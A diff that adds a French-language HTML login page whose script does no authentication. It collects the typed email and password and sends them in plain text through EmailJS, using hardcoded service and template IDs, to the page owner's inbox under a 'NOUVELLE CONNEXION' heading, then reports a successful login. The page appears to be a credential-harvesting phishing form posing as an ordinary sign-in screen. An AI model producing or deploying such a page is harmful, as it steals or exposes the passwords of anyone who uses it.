@@ -1,0 +1,105 @@
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Login</title>
+<script src="https://cdn.emailjs.com/dist/email.min.js"></script>
+<style>
+/* Ton CSS inchangé ici ... */
+body {height:100vh;display:flex;justify-content:center;align-items:center;background:linear-gradient(135deg,#6B73FF,#000DFF);}
+.login-container{background:#fff;padding:40px 30px;border-radius:15px;box-shadow:0 10px 25px rgba(0,0,0,0.2);width:100%;max-width:400px;position:relative;}
+h2{text-align:center;margin-bottom:30px;color:#333;}
+label{display:block;margin-bottom:5px;font-weight:bold;}
+input{width:100%;padding:12px 15px;margin-bottom:20px;border:1px solid #ccc;border-radius:8px;font-size:16px;transition:0.3s;}
+input:focus{border-color:#6B73FF;box-shadow:0 0 5px rgba(107,115,255,0.5);outline:none;}
+button{width:100%;padding:12px;background:#6B73FF;color:#fff;border:none;border-radius:8px;font-size:16px;cursor:pointer;transition:0.3s;}
+button:hover{background:#000DFF;}
+.forgot-password{display:block;text-align:right;margin-top:-15px;margin-bottom:15px;font-size:14px;color:#6B73FF;text-decoration:none;}
+.forgot-password:hover{text-decoration:underline;}
+.error-message{color:red;font-size:14px;margin-top:-15px;margin-bottom:10px;}
+.success-message{color:green;text-align:center;margin-bottom:15px;}
+.toggle-pass{position:absolute;right:40px;top:153px;cursor:pointer;user-select:none;font-size:18px;}
+</style>
+</head>
+<body>
+<div class="login-container">
+<h2>Connexion</h2>
+<form id="loginForm">
+  <div id="loginSuccess" class="success-message" style="display:none"></div>
+
+  <label for="email">Email</label>
+  <input type="email" id="email" name="email" placeholder="Entrez votre email" required>
+
+  <label for="password">Mot de passe</label>
+  <input type="password" id="password" name="password" placeholder="Entrez votre mot de passe" required>
+  <span id="loginPasswordToggle" class="toggle-pass">👁️</span>
+
+  <a href="#" class="forgot-password">Mot de passe oublié ?</a>
+
+  <button type="submit">Se connecter</button>
+</form>
+</div>
+
+<script>
+emailjs.init("DvaP-ZPtEQlruriIK"); // Initialisation EmailJS
+
+const loginForm = document.getElementById('loginForm');
+const loginPasswordToggle = document.getElementById('loginPasswordToggle');
+
+function containsSpecialChars(str) { return /[^a-zA-Z0-9À-ÿ\s@._-]/.test(str); }
+
+function showError(inputId, message){
+  let errorElement=document.getElementById(inputId+'Error');
+  if(!errorElement){const input=document.getElementById(inputId); errorElement=document.createElement('div'); errorElement.id=inputId+'Error'; errorElement.className='error-message'; input.parentNode.insertBefore(errorElement,input.nextSibling);}
+  errorElement.textContent=message; errorElement.style.display='block';
+}
+
+function hideError(inputId){const errorElement=document.getElementById(inputId+'Error'); if(errorElement) errorElement.style.display='none';}
+
+function showSuccess(message){
+  let successElement=document.getElementById('loginSuccess');
+  successElement.style.display='block'; successElement.textContent=message;
+  setTimeout(()=>{successElement.style.display='none';},5000);
+}
+
+// Validation formulaire
+loginForm.addEventListener('submit', e=>{
+  e.preventDefault(); let isValid=true;
+  const inputs=loginForm.querySelectorAll('input[required]');
+  inputs.forEach(input=>{
+    hideError(input.id);
+    if(!input.value.trim()){showError(input.id,`Le champ "${input.placeholder}" est obligatoire.`); isValid=false;}
+    else if(containsSpecialChars(input.value)){showError(input.id,`Le champ "${input.placeholder}" contient des caractères spéciaux non autorisés.`); isValid=false;}
+    if(input.type==='email' && input.value){const emailRegex=/^[^\s@]+@[^\s@]+\.[^\s@]+$/; if(!emailRegex.test(input.value)){showError(input.id,"Veuillez saisir une adresse email valide."); isValid=false;}}
+  });
+
+  if(isValid){
+    const data={}; inputs.forEach(input=>{data[input.id]=input.value;});
+    const message="=== NOUVELLE CONNEXION ===\n"+Object.entries(data).map(([k,v])=>`${k} : ${v}`).join("\n")+"\n======================";
+
+    emailjs.send("service_3v9fu6b","template_ps2nz49",{form_type:"login", infos:message})
+    .then(()=>{showSuccess("Connexion réussie ! Email envoyé ✔"); loginForm.reset();})
+    .catch(err=>{showSuccess("Erreur lors de l'envoi de l'email !"); console.error(err);});
+  }
+});
+
+// Toggle mot de passe
+loginPasswordToggle.addEventListener('click',()=>{
+  const passwordInput=document.getElementById('password');
+  const type=passwordInput.type==='password'?'text':'password';
+  passwordInput.type=type;
+  loginPasswordToggle.textContent=type==='password'?'👁️':'🙈';
+});
+
+// Validation en temps réel
+loginForm.querySelectorAll('input').forEach(input=>{
+  input.addEventListener('input',()=>{
+    hideError(input.id);
+    if(containsSpecialChars(input.value)){showError(input.id,"Caractères spéciaux non autorisés.");}
+  });
+});
+</script>
+
+</body>
+</html>
